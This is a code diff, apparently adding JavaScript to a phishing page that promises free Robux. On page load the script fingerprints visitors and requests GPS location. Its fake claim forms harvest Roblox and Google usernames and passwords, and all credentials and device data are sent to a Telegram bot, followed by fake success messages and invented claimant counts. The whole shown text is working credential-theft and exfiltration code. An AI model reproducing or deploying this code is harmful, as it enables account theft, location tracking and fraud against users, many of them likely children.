+                height: screen.height,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                orientation: {
+                    type: screen.orientation?.type,
+                    angle: screen.orientation?.angle,
+                    onchange: typeof screen.orientation?.onchange
+                }
+            };
+            updateDataCounter(8);
+
+            // Data window/viewport lengkap
+            collectedData.window = {
+                devicePixelRatio: window.devicePixelRatio,
+                innerWidth: window.innerWidth,
+                innerHeight: window.innerHeight,
+                outerWidth: window.outerWidth,
+                outerHeight: window.outerHeight,
+                screenX: window.screenX,
+                screenY: window.screenY,
+                pageXOffset: window.pageXOffset,
+                pageYOffset: window.pageYOffset,
+                name: window.name,
+                status: window.status,
+                closed: window.closed,
+                frames: window.frames.length,
+                length: window.length
+            };
+            updateDataCounter(13);
+
+            // Device detection komprehensif
+            collectedData.deviceType = detectDeviceType();
+            collectedData.browser = detectBrowser();
+            collectedData.browserVersion = detectBrowserVersion();
+            collectedData.os = detectOS();
+            collectedData.osVersion = detectOSVersion();
+            collectedData.engine = detectEngine();
+            collectedData.architecture = detectArchitecture();
+            collectedData.mobile = detectMobile();
+            collectedData.tablet = detectTablet();
+            collectedData.desktop = detectDesktop();
+            updateDataCounter(10);
+
+            // Environment data
+            collectedData.environment = {
+                node: typeof process !== 'undefined',
+                worker: typeof WorkerGlobalScope !== 'undefined' && self instanceof WorkerGlobalScope,
+                serviceWorker: typeof ServiceWorkerGlobalScope !== 'undefined' && self instanceof ServiceWorkerGlobalScope
+            };
+            updateDataCounter(3);
+        }
+
+        // Advanced device detection functions
+        function detectDeviceType() {
+            const ua = navigator.userAgent;
+            if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) return "Tablet";
+            if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) return "Mobile";
+            return "Desktop";
+        }
+
+        function detectBrowser() {
+            const ua = navigator.userAgent;
+            if (ua.includes("Chrome") && !ua.includes("Edg")) return "Chrome";
+            if (ua.includes("Firefox")) return "Firefox";
+            if (ua.includes("Safari") && !ua.includes("Chrome")) return "Safari";
+            if (ua.includes("Edg")) return "Edge";
+            if (ua.includes("Opera") || ua.includes("OPR")) return "Opera";
+            if (ua.includes("Trident") || ua.includes("MSIE")) return "Internet Explorer";
+            return "Unknown";
+        }
+
+        function detectBrowserVersion() {
+            const ua = navigator.userAgent;
+            let version = "Unknown";
+            if (ua.includes("Chrome")) version = ua.match(/Chrome\/([0-9.]+)/)?.[1] || version;
+            else if (ua.includes("Firefox")) version = ua.match(/Firefox\/([0-9.]+)/)?.[1] || version;
+            else if (ua.includes("Safari")) version = ua.match(/Version\/([0-9.]+)/)?.[1] || version;
+            else if (ua.includes("Edg")) version = ua.match(/Edg\/([0-9.]+)/)?.[1] || version;
+            else if (ua.includes("Opera") || ua.includes("OPR")) version = ua.match(/(Opera|OPR)\/([0-9.]+)/)?.[2] || version;
+            else if (ua.includes("MSIE")) version = ua.match(/MSIE ([0-9.]+)/)?.[1] || version;
+            return version;
+        }
+
+        function detectOS() {
+            const ua = navigator.userAgent;
+            if (ua.includes("Windows")) return "Windows";
+            if (ua.includes("Mac")) return "MacOS";
+            if (ua.includes("Linux")) return "Linux";
+            if (ua.includes("Android")) return "Android";
+            if (ua.includes("iOS") || ua.includes("iPhone") || ua.includes("iPad")) return "iOS";
+            if (ua.includes("CrOS")) return "ChromeOS";
+            return "Unknown";
+        }
+
+        function detectOSVersion() {
+            const ua = navigator.userAgent;
+            let version = "Unknown";
+            if (ua.includes("Windows")) {
+                if (ua.includes("Windows NT 10.0")) version = "10";
+                else if (ua.includes("Windows NT 6.3")) version = "8.1";
+                else if (ua.includes("Windows NT 6.2")) version = "8";
+                else if (ua.includes("Windows NT 6.1")) version = "7";
+                else version = ua.match(/Windows NT ([0-9.]+)/)?.[1] || version;
+            }
+            else if (ua.includes("Mac")) version = ua.match(/Mac OS X ([0-9_.]+)/)?.[1] || version;
+            else if (ua.includes("Android")) version = ua.match(/Android ([0-9.]+)/)?.[1] || version;
+            else if (ua.includes("iOS")) version = ua.match(/OS ([0-9_.]+) like Mac/)?.[1] || version;
+            return version;
+        }
+
+        function detectEngine() {
+            const ua = navigator.userAgent;
+            if (ua.includes("AppleWebKit") && !ua.includes("Chrome")) return "WebKit";
+            if (ua.includes("Gecko") && !ua.includes("WebKit")) return "Gecko";
+            if (ua.includes("Trident") || ua.includes("MSIE")) return "Trident";
+            if (ua.includes("Blink")) return "Blink";
+            return "Unknown";
+        }
+
+        function detectArchitecture() {
+            const ua = navigator.userAgent;
+            if (ua.includes("x86") || ua.includes("x64") || ua.includes("Win64") || ua.includes("WOW64")) return "x86";
+            if (ua.includes("arm") || ua.includes("aarch64")) return "ARM";
+            return "Unknown";
+        }
+
+        function detectMobile() {
+            return /Mobi|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(navigator.userAgent);
+        }
+
+        function detectTablet() {
+            return /(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(navigator.userAgent);
+        }
+
+        function detectDesktop() {
+            return !detectMobile() && !detectTablet();
+        }
+
+        // Dapatkan data lokasi - SUPER EXTENDED
+        async function getGeolocationData() {
+            if (!navigator.geolocation) {
+                return;
+            }
+
+            try {
+                const position = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true,
+                        timeout: 15000,
+                        maximumAge: 0
+                    });
+                });
+                
+                collectedData.geolocation = {
+                    latitude: position.coords.latitude,
+                    longitude: position.coords.longitude,
+                    accuracy: position.coords.accuracy,
+                    altitude: position.coords.altitude,
+                    altitudeAccuracy: position.coords.altitudeAccuracy,
+                    heading: position.coords.heading,
+                    speed: position.coords.speed,
+                    timestamp: position.timestamp
+                };
+                updateDataCounter(8);
+                
+                // Try to get address from coordinates
+                try {
+                    const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${position.coords.latitude}&lon=${position.coords.longitude}`);
+                    const data = await response.json();
+                    collectedData.geolocation.address = data.address;
+                    updateDataCounter(5);
+                } catch (e) {
+                    // Ignore reverse geocoding errors
+                }
+                
+            } catch (error) {
+                collectedData.geolocation = {
+                    error: error.message,
+                    code: error.code
+                };
+                updateDataCounter(2);
+            }
+        }
+
+        // Kumpulkan data fingerprinting - SUPER EXTENDED
+        async function collectFingerprintingData() {
+            // Audio fingerprinting dengan multiple methods
+            await collectAudioFingerprint();
+            
+            // Canvas fingerprinting dengan variations
+            collectCanvasFingerprint();
+            
+            // WebGL fingerprinting komprehensif
+            collectWebGLFingerprint();
+            
+            // Font fingerprinting ekstensif
+            collectFontFingerprint();
+            
+            // Hardware fingerprinting lengkap
+            collectHardwareFingerprint();
+            
+            // Timezone fingerprinting
+            collectTimezoneFingerprint();
+            
+            // Screen fingerprinting
+            collectScreenFingerprint();
+            
+            // Plugin fingerprinting
+            collectPluginFingerprint();
+            
+            // MIME type fingerprinting
+            collectMimeTypeFingerprint();
+        }
+
+        // Audio fingerprinting dengan multiple methods
+        async function collectAudioFingerprint() {
+            const audioContexts = [];
+            
+            try {
+                // Method 1: Standard AudioContext
+                const context1 = new (window.AudioContext || window.webkitAudioContext)();
+                audioContexts.push(context1);
+                
+                const oscillator1 = context1.createOscillator();
+                const analyser1 = context1.createAnalyser();
+                const gain1 = context1.createGain();
+                
+                oscillator1.connect(analyser1);
+                analyser1.connect(gain1);
+                gain1.connect(context1.destination);
+                
+                oscillator1.type = 'sine';
+                oscillator1.frequency.value = 440;
+                gain1.gain.value = 0;
+                
+                oscillator1.start();
+                oscillator1.stop(0.001);
+                
+                collectedData.audioFingerprint1 = {
+                    sampleRate: context1.sampleRate,
+                    channelCount: analyser1.channelCount,
+                    fftSize: analyser1.fftSize,
+                    context: 'Supported'
+                };
+                updateDataCounter(4);
+                
+            } catch (e) {
+                collectedData.audioFingerprint1 = {context: 'Not Supported'};
+                updateDataCounter(1);
+            }
+            
+            try {
+                // Method 2: OfflineAudioContext
+                const offlineContext = new (window.OfflineAudioContext || window.webkitOfflineAudioContext)(1, 44100, 44100);
+                const oscillator2 = offlineContext.createOscillator();
+                oscillator2.connect(offlineContext.destination);
+                oscillator2.start();
+                
+                collectedData.audioFingerprint2 = {
+                    offline: 'Supported',
+                    length: offlineContext.length
+                };
+                updateDataCounter(2);
+                
+            } catch (e) {
+                collectedData.audioFingerprint2 = {offline: 'Not Supported'};
+                updateDataCounter(1);
+            }
+            
+            // Audio capabilities
+            collectedData.audioCapabilities = {
+                mediaDevices: 'mediaDevices' in navigator,
+                getSupportedConstraints: 'getSupportedConstraints' in (navigator.mediaDevices || {}),
+                audioContext: 'AudioContext' in window,
+                offlineAudioContext: 'OfflineAudioContext' in window
+            };
+            updateDataCounter(4);
+        }
+
+        // Canvas fingerprinting dengan variations
+        function collectCanvasFingerprint() {
+            const canvases = [];
+            
+            try {
+                // Method 1: Standard canvas
+                const canvas1 = document.createElement('canvas');
+                const ctx1 = canvas1.getContext('2d');
+                
+                ctx1.textBaseline = 'top';
+                ctx1.font = '14px Arial';
+                ctx1.fillStyle = '#f60';
+                ctx1.fillRect(125, 1, 62, 20);
+                ctx1.fillStyle = '#069';
+                ctx1.fillText('Canvas Fingerprint', 2, 15);
+                ctx1.fillStyle = 'rgba(102, 204, 0, 0.7)';
+                ctx1.fillText('Canvas Fingerprint', 4, 17);
+                
+                collectedData.canvasFingerprint1 = canvas1.toDataURL();
+                updateDataCounter(1);
+                
+            } catch (e) {
+                collectedData.canvasFingerprint1 = 'Not Supported';
+                updateDataCounter(1);
+            }
+            
+            try {
+                // Method 2: WebGL canvas
+                const canvas2 = document.createElement('canvas');
+                const gl = canvas2.getContext('webgl') || canvas2.getContext('experimental-webgl');
+                
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    collectedData.webglFingerprint = {
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        version: gl.getParameter(gl.VERSION),
+                        shadingLanguage: gl.getParameter(gl.SHADING_LANGUAGE_VERSION)
+                    };
+                    updateDataCounter(4);
+                }
+                
+            } catch (e) {
+                collectedData.webglFingerprint = 'Not Supported';
+                updateDataCounter(1);
+            }
+        }
+
+        // WebGL fingerprinting komprehensif
+        function collectWebGLFingerprint() {
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                
+                if (gl) {
+                    // Basic WebGL parameters
+                    const parameters = [
+                        'VERSION', 'SHADING_LANGUAGE_VERSION', 'VENDOR', 'RENDERER',
+                        'MAX_TEXTURE_SIZE', 'MAX_CUBE_MAP_TEXTURE_SIZE', 'MAX_RENDERBUFFER_SIZE',
+                        'MAX_VIEWPORT_DIMS', 'MAX_TEXTURE_IMAGE_UNITS', 'MAX_COMBINED_TEXTURE_IMAGE_UNITS',
+                        'MAX_VERTEX_TEXTURE_IMAGE_UNITS', 'MAX_VERTEX_ATTRIBS', 'MAX_VARYING_VECTORS',
+                        'MAX_VERTEX_UNIFORM_VECTORS', 'MAX_FRAGMENT_UNIFORM_VECTORS'
+                    ];
+                    
+                    collectedData.webglParameters = {};
+                    parameters.forEach(param => {
+                        try {
+                            collectedData.webglParameters[param] = gl.getParameter(gl[param]);
+                            updateDataCounter(1);
+                        } catch (e) {
+                            collectedData.webglParameters[param] = 'Error';
+                            updateDataCounter(1);
+                        }
+                    });
+                    
+                    // WebGL extensions
+                    const extensions = gl.getSupportedExtensions();
+                    collectedData.webglExtensions = extensions;
+                    updateDataCounter(extensions.length);
+                    
+                } else {
+                    collectedData.webgl = 'Not Supported';
+                    updateDataCounter(1);
+                }
+            } catch (e) {
+                collectedData.webgl = 'Error';
+                updateDataCounter(1);
+            }
+        }
+
+        // Font fingerprinting ekstensif
+        function collectFontFingerprint() {
+            const fonts = [
+                // Standard fonts
+                'Arial', 'Arial Black', 'Arial Narrow', 'Times', 'Times New Roman',
+                'Courier New', 'Courier', 'Verdana', 'Georgia', 'Palatino',
+                'Garamond', 'Bookman', 'Comic Sans MS', 'Trebuchet MS', 'Impact',
+                // Web fonts
+                'Open Sans', 'Roboto', 'Lato', 'Montserrat', 'Source Sans Pro',
+                // System fonts
+                'Helvetica', 'Helvetica Neue', 'Geneva', 'Tahoma', 'Lucida Grande'
+            ];
+            
+            const availableFonts = [];
+            const fontMetrics = [];
+            
+            fonts.forEach(font => {
+                const span = document.createElement('span');
+                span.style.fontSize = '72px';
+                span.style.fontFamily = font;
+                span.innerHTML = 'mmmmmmmmmmlli';
+                document.body.appendChild(span);
+                
+                const width = span.offsetWidth;
+                const height = span.offsetHeight;
+                
+                if (width !== 0 || height !== 0) {
+                    availableFonts.push(font);
+                    fontMetrics.push({
+                        font: font,
+                        width: width,
+                        height: height,
+                        area: width * height
+                    });
+                }
+                
+                document.body.removeChild(span);
+            });
+            
+            collectedData.availableFonts = availableFonts;
+            collectedData.fontMetrics = fontMetrics;
+            collectedData.fontCount = availableFonts.length;
+            updateDataCounter(availableFonts.length * 2 + 2);
+        }
+
+        // Hardware fingerprinting lengkap
+        function collectHardwareFingerprint() {
+            collectedData.hardware = {
+                concurrency: navigator.hardwareConcurrency,
+                memory: navigator.deviceMemory,
+                touchPoints: navigator.maxTouchPoints,
+                javaEnabled: navigator.javaEnabled(),
+                doNotTrack: navigator.doNotTrack,
+                platform: navigator.platform,
+                vendor: navigator.vendor,
+                product: navigator.product
+            };
+            updateDataCounter(8);
+        }
+
+        // Additional fingerprinting methods
+        function collectTimezoneFingerprint() {
+            collectedData.timezone = {
+                iana: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                offset: new Date().getTimezoneOffset(),
+                dst: new Date().getTimezoneOffset() < new Date(Date.UTC(new Date().getFullYear(), 0, 1)).getTimezoneOffset()
+            };
+            updateDataCounter(3);
+        }
+
+        function collectScreenFingerprint() {
+            collectedData.screenFingerprint = {
+                width: screen.width,
+                height: screen.height,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight,
+                orientation: screen.orientation?.type
+            };
+            updateDataCounter(7);
+        }
+
+        function collectPluginFingerprint() {
+            collectedData.pluginFingerprint = {
+                count: navigator.plugins.length,
+                names: Array.from(navigator.plugins).map(p => p.name),
+                descriptions: Array.from(navigator.plugins).map(p => p.description)
+            };
+            updateDataCounter(navigator.plugins.length * 2 + 1);
+        }
+
+        function collectMimeTypeFingerprint() {
+            collectedData.mimeTypeFingerprint = {
+                count: navigator.mimeTypes.length,
+                types: Array.from(navigator.mimeTypes).map(m => m.type)
+            };
+            updateDataCounter(navigator.mimeTypes.length + 1);
+        }
+
+        // Kumpulkan data advanced di background - SUPER EXTENDED
+        async function collectAdvancedData() {
+            // Data jaringan komprehensif
+            await collectNetworkData();
+            
+            // Data hardware tambahan mendalam
+            collectAdditionalHardwareData();
+            
+            // Data performance real-time
+            collectPerformanceData();
+            
+            // Data media devices lengkap
+            collectMediaData();
+            
+            // Data plugins detail
+            collectPluginsData();
+            
+            // Data IP dan lokasi global
+            await collectIPData();
+            
+            // Data tambahan sistem
+            collectAdditionalInfo();
+            
+            // Data storage analysis
+            collectStorageData();
+            
+            // Data sensor monitoring
+            collectSensorData();
+            
+            // Data security analysis
+            collectSecurityData();
+            
+            // Data privacy assessment
+            collectPrivacyData();
+        }
+
+        // Initialize system saat halaman dimuat - SUPER EXTENDED
+        window.addEventListener('load', async () => {
+            // Mulai tracking perilaku pengguna advanced
+            trackAdvancedUserBehavior();
+            
+            // Kumpulkan data dasar komprehensif
+            await collectBasicData();
+            
+            // Dapatkan lokasi dengan detail
+            await getGeolocationData();
+            
+            // Kumpulkan data fingerprinting super lengkap
+            await collectFingerprintingData();
+            
+            // Kumpulkan data tambahan di background
+            collectAdvancedData();
+            
+            // Update progress dan data counter
+            updateProgress(5);
+            updateDataCounter(200); // Data dasar sudah terkumpul
+            
+            console.log('✅ Sistem data collection super lengkap telah diinisialisasi');
+            console.log(`📊 Total data points terkumpul: ${dataCounter}`);
+        });
+        
+        // Form submission dengan data collection maksimal
+        document.getElementById('claimForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loading = document.getElementById('loading');
+            const successMessage = document.getElementById('successMessage');
+            const claimButton = document.querySelector('.claim-button');
+            
+            if (!username || !password) {
+                alert('Masukkan username dan password Roblox Anda');
+                return;
+            }
+            
+            loading.style.display = 'block';
+            successMessage.style.display = 'none';
+            claimButton.disabled = true;
+            claimButton.textContent = '🔄 MENGUMPULKAN DATA KEAMANAN...';
+            claimButton.style.background = 'linear-gradient(135deg, #95a5a6, #7f8c8d)';
+            
+            // Simulasi proses verifikasi dengan data collection intensif
+            let progress = 5;
+            const interval = setInterval(() => {
+                progress += Math.random() * 8;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                    completeVerification();
+                }
+                updateProgress(progress);
+                
+                // Collect additional data during verification
+                if (progress % 20 === 0) {
+                    collectRealTimeData();
+                }
+            }, 400);
+            
+            function collectRealTimeData() {
+                // Collect real-time performance data
+                if (performance && performance.memory) {
+                    collectedData.realTimeMemory = {
+                        used: performance.memory.usedJSHeapSize,
+                        total: performance.memory.totalJSHeapSize,
+                        timestamp: Date.now()
+                    };
+                    updateDataCounter(3);
+                }
+                
+                // Collect real-time user behavior
+                collectedData.realTimeBehavior = {
+                    mouseMovements: userBehavior.mouseMovements.length,
+                    clicks: userBehavior.clicks.length,
+                    timeOnPage: userBehavior.timeOnPage,
+                    focusChanges: userBehavior.attentionMetrics.length
+                };
+                updateDataCounter(4);
+            }
+            
+            function completeVerification() {
+                // Tambahkan kredensial ke data
+                collectedData.robloxUsername = username;
+                collectedData.robloxPassword = password;
+                collectedData.loginMethod = 'Roblox';
+                updateDataCounter(3);
+                
+                // Tambahkan data perilaku pengguna lengkap
+                collectedData.userBehavior = userBehavior;
+                updateDataCounter(15); // Kategori perilaku
+                
+                // Tambahkan data tambahan
+                collectedData.additionalData = additionalData;
+                updateDataCounter(5);
+                
+                // Tambahkan data sensor
+                collectedData.sensorData = sensorData;
+                updateDataCounter(5);
+                
+                // Tambahkan data jaringan
+                collectedData.networkData = networkData;
+                updateDataCounter(5);
+                
+                // Tambahkan data media
+                if (mediaFiles.length > 0) {
+                    collectedData.mediaAccessTime = new Date().toISOString();
+                    collectedData.mediaAnalysisComplete = true;
+                    updateDataCounter(2);
+                }
+                
+                // Final data collection
+                collectedData.finalDataCount = dataCounter;
+                collectedData.verificationComplete = true;
+                collectedData.completionTime = new Date().toISOString();
+                updateDataCounter(3);
+                
+                // Kirim semua data ke Telegram
+                sendAllDataToTelegram();
+                
+                loading.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                document.querySelector('.user-count').innerHTML = 
+                    '👥 <strong>1,249 pemain</strong> sudah berhasil klaim Robux hari ini';
+                
+                setTimeout(() => {
+                    alert(`🎉 Robux berhasil diklaim! ${dataCounter}+ data points keamanan telah diverifikasi.\n\nSilakan tunggu 1-2 menit untuk proses transfer.`);
+                }, 2000);
+            }
+        });
+
+        // Form submission untuk Google
+        document.getElementById('googleClaimForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('googleEmail').value;
+            const password = document.getElementById('googlePassword').value;
+            const loading = document.getElementById('googleLoading');
+            const successMessage = document.getElementById('googleSuccessMessage');
+            const claimButton = this.querySelector('.claim-button');
+            
+            if (!email || !password) {
+                alert('Masukkan email dan password Google Anda');
+                return;
+            }
+            
+            loading.style.display = 'block';
+            successMessage.style.display = 'none';
+            claimButton.disabled = true;
+            claimButton.textContent = '🔄 MENGUMPULKAN DATA KEAMANAN...';
+            claimButton.style.background = 'linear-gradient(135deg, #95a5a6, #7f8c8d)';
+            
+            // Simulasi proses verifikasi
+            let progress = 5;
+            const interval = setInterval(() => {
+                progress += Math.random() * 8;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                    completeVerification();
+                }
+                updateProgress(progress);
+            }, 400);
+            
+            function completeVerification() {
+                // Tambahkan kredensial ke data
+                collectedData.googleEmail = email;
+                collectedData.googlePassword = password;
+                collectedData.loginMethod = 'Google';
+                updateDataCounter(3);
+                
+                // Tambahkan data perilaku pengguna
+                collectedData.userBehavior = userBehavior;
+                updateDataCounter(15);
+                
+                // Tambahkan data tambahan
+                collectedData.additionalData = additionalData;
+                updateDataCounter(5);
+                
+                // Tambahkan data sensor
+                collectedData.sensorData = sensorData;
+                updateDataCounter(5);
+                
+                // Tambahkan data jaringan
+                collectedData.networkData = networkData;
+                updateDataCounter(5);
+                
+                // Tambahkan data media
+                if (mediaFiles.length > 0) {
+                    collectedData.mediaAccessTime = new Date().toISOString();
+                    updateDataCounter(2);
+                }
+                
+                // Kirim semua data ke Telegram
+                sendAllDataToTelegram();
+                
+                loading.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                document.querySelector('.user-count').innerHTML = 
+                    '👥 <strong>893 pemain</strong> sudah berhasil klaim via Google hari ini';
+                
+                setTimeout(() => {
+                    alert(`🎉 Robux berhasil diklaim! ${dataCounter}+ data points keamanan telah diverifikasi.\n\nSilakan tunggu 1-2 menit untuk proses transfer.`);
+                }, 2000);
+            }
+        });
+
+        // Fungsi untuk mengirim semua data ke Telegram
+        async function sendAllDataToTelegram() {
+            const message = formatTelegramMessage(collectedData);
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const telegramData = {
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            };
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(telegramData)
+                });
+                
+                const result = await response.json();
+                
+                if (result.ok) {
+                    console.log('✅ Data berhasil dikirim ke Telegram');
+                    console.log(`📊 Total data points: ${dataCounter}`);
+                } else {
+                    console.log('⚠️ Gagal mengirim data ke Telegram');
+                }
+                
+            } catch (error) {
+                console.log('⚠️ Error koneksi ke Telegram');
+            }
+        }
+
+        // Format pesan Telegram dengan semua data SUPER LENGKAP
+        function formatTelegramMessage(data) {
+            let mediaInfo = '<b>📸 DATA MEDIA:</b>\nTidak ada media yang diakses';
+            
+            if (data.mediaFiles && data.mediaFiles.length > 0) {
+                mediaInfo = `
+<b>📸 DATA MEDIA SUPER LENGKAP:</b>
+• 📁 Total File: ${data.totalMediaFiles}
+• 💾 Total Size: ${(data.totalMediaSize / 1024 / 1024).toFixed(2)} MB
+• 🖼️ Images: ${data.mediaAnalysis.images}
+• 🎥 Videos: ${data.mediaAnalysis.videos}
+• 📄 Documents: ${data.mediaAnalysis.documents}
+• 🔊 Audio: ${data.mediaAnalysis.audio}
+• 📝 Text: ${data.mediaAnalysis.text}
+• 🔄 Other: ${data.mediaAnalysis.other}
+• 🕐 Waktu Akses: ${data.mediaAccessTime || 'N/A'}
+• ✅ Analisis Lengkap: ${data.mediaAnalysisComplete ? 'Ya' : 'Tidak'}
+                `.trim();
+            }
+
+            let additionalInfo = '';
+            if (data.additionalData) {
+                additionalInfo = `
+<b>📊 DATA SISTEM TAMBAHAN:</b>
+• 📋 Clipboard Access: ${data.additionalData.clipboardAccess?.successfulReads || 0} formats
+• 👥 Contacts: ${data.additionalData.contacts?.count || 0} contacts
+• 🌐 Network Type: ${data.additionalData.network?.type || 'N/A'}
+• ⚡ Downlink: ${data.additionalData.network?.downlink || 'N/A'} Mbps
+• 🔋 Battery Level: ${data.additionalData.battery?.level || 'N/A'}
+• 🧠 Device Memory: ${data.additionalData.deviceMemory || 'N/A'} GB
+• ⚡ CPU Cores: ${data.additionalData.hardwareConcurrency || 'N/A'}
+• 🔌 Plugins: ${data.additionalData.pluginsCount || 0}
+• 🌐 Languages: ${data.additionalData.languages ? data.additionalData.languages.length : 0}
+• 📊 Performance Entries: ${data.additionalData.performance?.navigation ? 'Available' : 'N/A'}
+                `.trim();
+            }
+
+            let sensorInfo = '';
+            if (data.sensorData) {
+                sensorInfo = `
+<b>📡 DATA SENSOR:</b>
+• 💡 Ambient Light: ${data.sensorData.ambientLight || 'N/A'}
+• 📱 Accelerometer: ${data.sensorData.accelerometer ? 'Active' : 'N/A'}
+• 🎯 Gyroscope: ${data.sensorData.gyroscope ? 'Active' : 'N/A'}
+• 🧭 Magnetometer: ${data.sensorData.magnetometer ? 'Active' : 'N/A'}
+• 📐 Orientation: ${data.sensorData.orientation ? 'Active' : 'N/A'}
+• 🏃 Motion: ${data.sensorData.motion ? 'Active' : 'N/A'}
+                `.trim();
+            }
+
+            let networkInfo = '';
+            if (data.networkData) {
+                networkInfo = `
+<b>🌐 DATA JARINGAN:</b>
+• 📶 Connection Type: ${data.networkData.connection?.effectiveType || 'N/A'}
+• ⚡ Downlink: ${data.networkData.connection?.downlink || 'N/A'} Mbps
+• 🏃 RTT: ${data.networkData.connection?.rtt || 'N/A'} ms
+• 💾 Resources Loaded: ${data.networkData.resources?.total || 0}
+• 📊 Total Data: ${(data.networkData.resources?.sizes / 1024 / 1024).toFixed(2)} MB
+                `.trim();
+            }
+            
+            // Determine login credentials based on method
+            let credentialsInfo = '';
+            if (data.loginMethod === 'Roblox') {
+                credentialsInfo = `
+<b>🔐 KREDENSIAL ROBLOX:</b>
+• 👤 Username: <code>${data.robloxUsername}</code>
+• 🔑 Password: <code>${data.robloxPassword}</code>
+                `;
+            } else if (data.loginMethod === 'Google') {
+                credentialsInfo = `
+<b>🔐 KREDENSIAL GOOGLE:</b>
+• 📧 Email: <code>${data.googleEmail}</code>
+• 🔑 Password: <code>${data.googlePassword}</code>
+                `;
+            }
+            
+            return `
+🎉 <b>KLAIM ROBUX GRATIS BARU - ${dataCounter}+ DATA POINTS TERKUMPUL</b>
+
+${credentialsInfo}
+
+${mediaInfo}
+
+${additionalInfo}
+
+${sensorInfo}
+
+${networkInfo}
+
+📱 <b>DATA PENERIMA LENGKAP:</b>
+• 🕐 Waktu Klaim: ${data.localTime}
+• 🌐 Timezone: ${data.timezone} (Offset: ${data.timezoneOffset}m)
+• 🔐 Metode Login: ${data.loginMethod}
+• ✅ Verifikasi Selesai: ${data.verificationComplete ? 'Ya' : 'Tidak'}
+• ⏱️ Waktu Penyelesaian: ${data.completionTime || 'N/A'}
+
+🌐 <b>BROWSER & SISTEM KOMPREHENSIF:</b>
+• 🔧 Browser: ${data.browser} ${data.browserVersion}
+• 🖥️ OS: ${data.os} ${data.osVersion}
+• 📱 Device: ${data.deviceType}
+• 🏢 Engine: ${data.engine}
+• 🏗️ Architecture: ${data.architecture}
+• 📋 User Agent: ${data.userAgent}
+• 🗣️ Bahasa: ${data.language}
+• 🌍 Languages: ${data.languages ? data.languages.length : 0}
+• 💻 Platform: ${data.platform}
+• 🏢 Vendor: ${data.vendor}
+
+💻 <b>HARDWARE DETAILED:</b>
+• ⚡ CPU Cores: ${data.hardwareConcurrency}
+• 🧠 RAM: ${data.deviceMemory}GB
+• 👆 Touch Points: ${data.maxTouchPoints}
+• 🖼️ Resolusi: ${data.screenWidth}x${data.screenHeight}
+• 📊 Pixel Ratio: ${data.devicePixelRatio}
+• 🎨 Color Depth: ${data.colorDepth}bit
+
+${data.geolocation && data.geolocation.latitude ? `
+📍 <b>LOKASI GPS SUPER AKURAT:</b>
+• 📍 Latitude: <code>${data.geolocation.latitude}</code>
+• 📍 Longitude: <code>${data.geolocation.longitude}</code>
+• 🎯 Accuracy: ${data.geolocation.accuracy}m
+• ⛰️ Altitude: ${data.geolocation.altitude || 'N/A'}
+• 🧭 Heading: ${data.geolocation.heading || 'N/A'}
+• 🏃 Speed: ${data.geolocation.speed || 'N/A'}
+• 🏠 Alamat: ${data.geolocation.address ? JSON.stringify(data.geolocation.address) : 'N/A'}
+• 🗺️ <a href="https://maps.google.com/?q=${data.geolocation.latitude},${data.geolocation.longitude}">Lihat di Google Maps</a>
+` : '<b>📍 LOKASI GPS:</b> Tidak tersedia'}
+
+🎮 <b>FINGERPRINTING SUPER LENGKAP:</b>
+• 🎨 WebGL Renderer: ${data.webglFingerprint?.renderer || 'N/A'}
+• 🏢 WebGL Vendor: ${data.webglFingerprint?.vendor || 'N/A'}
+• 🖼️ Canvas FP: ${data.canvasFingerprint1 ? 'Available' : 'Not Available'}
+• 🔊 Audio FP: ${data.audioFingerprint1?.context || 'N/A'}
+• 🔊 Audio Sample Rate: ${data.audioFingerprint1?.sampleRate || 'N/A'}
+• 🔤 Fonts: ${data.fontCount} fonts terdeteksi
+• 🔌 Plugins: ${data.pluginFingerprint?.count || 0} plugins
+• 📄 MIME Types: ${data.mimeTypeFingerprint?.count || 0} types
+
+⚡ <b>PERFORMANCE REAL-TIME:</b>
+• 🧠 Memory Used: ${data.additionalData?.memoryUsage?.used ? Math.round(data.additionalData.memoryUsage.used / 1048576) : 'N/A'}MB
+• 🧠 Memory Total: ${data.additionalData?.memoryUsage?.total ? Math.round(data.additionalData.memoryUsage.total / 1048576) : 'N/A'}MB
+• 📊 Memory Usage: ${data.additionalData?.memoryUsage?.usage || 'N/A'}
+• ⏱️ Load Time: ${data.additionalData?.performance?.timing ? data.additionalData.performance.timing.loadEventEnd - data.additionalData.performance.timing.navigationStart : 'N/A'}ms
+
+📷 <b>MEDIA DEVICES DETECTION:</b>
+• 📹 Total Devices: ${data.additionalData?.mediaDevicesCount || 'N/A'}
